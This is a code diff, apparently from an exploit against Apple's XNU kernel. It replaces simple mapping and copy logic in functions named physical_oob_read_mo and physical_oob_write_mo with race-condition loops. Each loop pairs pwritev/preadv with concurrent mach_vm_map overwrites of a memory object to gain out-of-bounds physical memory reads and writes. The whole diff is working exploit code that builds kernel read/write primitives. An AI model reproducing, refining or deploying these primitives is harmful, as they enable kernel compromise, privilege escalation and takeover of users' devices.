@@ -785,49 +785,49 @@
   let success_read_count = 0n;
   let current_search_mapping_addr = 0n;
   function physical_oob_read_mo(mo, mo_offset, size, offset, buffer) {
+    uwrite64(target_object_sync_ptr, mo);
+    uwrite64(target_object_offset_sync_ptr, mo_offset);
+    uwrite64(iov + 0x00n, pc_address + 0x3f00n);
+    uwrite64(iov + 0x08n, offset + size);
     uwrite64(buffer, random_marker);
-
-    // Map MO at fresh address
-    let fresh_ptr = calloc(1n, 8n);
-    let map_kr = mach_vm_map(mach_task_self(), fresh_ptr, pc_size, 0n, VM_FLAGS_ANYWHERE, mo, mo_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-    let fresh_addr = uread64(fresh_ptr);
-    free(fresh_ptr);
-    if (map_kr != KERN_SUCCESS || fresh_addr == 0n) {
+    uwrite64(pc_address + 0x3f00n + offset, random_marker);
+    let read_race_succeeded = false;
+    let w = 0n;
+    for (let try_idx = 0n; try_idx < highiest_success_idx + 100n; try_idx++) {
+      uwrite64(race_sync_ptr, 1n);
+      w = pwritev(read_fd, iov, 1n, 0x3f00n);
+      cmp8_wait_for_change(race_sync_ptr, 1);
+      kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+      if (kr != KERN_SUCCESS) {
+        LOG("[-] mach_vm_map failed!!!");
+        exit(0n);
+      }
+      if (w == 0xFFFFFFFFFFFFFFFFn) {
+        let r = pread(read_fd, buffer, size, 0x3f00n + offset);
+        let marker = uread64(buffer);
+        if (marker != random_marker) {
+          read_race_succeeded = true;
+          success_read_count += 0x1n;
+          if (try_idx > highiest_success_idx) {
+            highiest_success_idx = try_idx;
+          }
+          break;
+        } else {
+          usleep(1n);
+        }
+      }
+      if (try_idx == 500n) {
+        break;
+      }
+    }
+    uwrite64(target_object_sync_ptr, 0n);
+    if (read_race_succeeded == false) {
       return 1n;
     }
-
-    let read_addr = fresh_addr + 0x3f00n + offset;
-    let marker = 0n;
-
-    // Allocate a destination buffer for mach_vm_copy
-    let dst_ptr = calloc(1n, 8n);
-    let dst_kr = mach_vm_allocate(mach_task_self(), dst_ptr, size, VM_FLAGS_ANYWHERE);
-    let dst_addr = uread64(dst_ptr);
-    free(dst_ptr);
-
-    if (dst_kr == KERN_SUCCESS && dst_addr != 0n) {
-      // Try mach_vm_copy: copies pages within the same task
-      // src=read_addr (MO page), dst=dst_addr (fresh alloc)
-      let copy_kr = mach_vm_copy(mach_task_self(), read_addr, size, dst_addr);
-      uwrite64(_marker_surface + 0x3F28n, copy_kr);  // DIAG
-      if (copy_kr == KERN_SUCCESS) {
-        marker = uread64(dst_addr);
-        uwrite64(_marker_surface + 0x3F30n, marker);
-      }
-      mach_vm_deallocate(mach_task_self(), dst_addr, size);
-    }
-
-    mach_vm_deallocate(mach_task_self(), fresh_addr, pc_size);
-    uwrite64(buffer, marker);
-
-    if (marker != random_marker && marker != 0n) {
-      highiest_success_idx = 1n;
-      return KERN_SUCCESS;
-    }
-    return 1n;
+    return KERN_SUCCESS;
   }
   function physical_oob_read_mo_with_retry(memory_object, seeking_offset, oob_size, oob_offset, read_buffer) {
-    for (let retry = 0n; retry < 10n; retry++) {
+    while (true) {
       kr = physical_oob_read_mo(memory_object, seeking_offset, oob_size, oob_offset, read_buffer);
       if (kr == KERN_SUCCESS) {
         break;
@@ -835,19 +835,22 @@
     }
   }
   function physical_oob_write_mo(mo, mo_offset, size, offset, buffer) {
-    // Main thread does OVERWRITE directly — same as read path
-    kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, mo, mo_offset, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-    uwrite64(_marker_surface + 0x3F18n, 0x444d573100000000n); // "DMW1" - overwrite done
-
-    let write_addr = pc_address + 0x3f00n + offset;
-    memcpy(write_addr, buffer, size);
-    uwrite64(_marker_surface + 0x3F18n, 0x444d573200000000n); // "DMW2" - after kernel write
-
-    kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-    if (kr != KERN_SUCCESS) {
-      LOG("[-] mach_vm_map restore failed!!!");
-      exit(0n);
+    uwrite64(target_object_sync_ptr, mo);
+    uwrite64(target_object_offset_sync_ptr, mo_offset);
+    uwrite64(iov + 0x00n, pc_address + 0x3f00n);
+    uwrite64(iov + 0x08n, offset + size);
+    pwrite(write_fd, buffer, size, 0x3f00n + offset);
+    for (let try_idx = 0n; try_idx < 20n; try_idx++) {
+      uwrite64(race_sync_ptr, 1n);
+      preadv(write_fd, iov, 1n, 0x3f00n);
+      cmp8_wait_for_change(race_sync_ptr, 1);
+      kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
+      if (kr != KERN_SUCCESS) {
+        LOG("[-] mach_vm_map failed!!!");
+        exit(0n);
+      }
     }
+    uwrite64(target_object_sync_ptr, 0n);
     return;
   }
   let control_socket = 0n;
